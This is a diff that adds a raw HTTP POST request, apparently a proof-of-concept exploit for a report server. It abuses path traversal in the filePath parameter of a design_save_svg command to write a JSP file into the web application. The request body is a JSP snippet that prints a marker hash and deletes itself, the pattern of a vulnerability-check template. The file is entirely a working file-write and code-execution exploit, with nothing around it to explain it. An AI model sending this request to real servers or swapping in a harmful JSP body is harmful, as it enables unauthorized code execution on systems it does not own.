@@ -1,0 +1,9 @@
+POST /WebReport/ReportServer?op=svginit&cmd=design_save_svg&filePath=chartmapsvg/../../../../WebReport/heawvb.svg.jsp HTTP/1.1
+Host: 
+Accept-Encoding: gzip
+Connection: keep-alive
+Content-Length: 171
+Content-Type: text/xml;charset=UTF-8
+User-Agent: Mozilla/5.0 (Windows NT 6.3; Trident/7.0; rv 11.0) like Gecko
+
+{"__CONTENT__":"<%out.println(\"227d4799c34cd32cd4d1316f249deb50\");new java.io.File(application.getRealPath(request.getServletPath())).delete();%>","__CHARSET__":"UTF-8"}
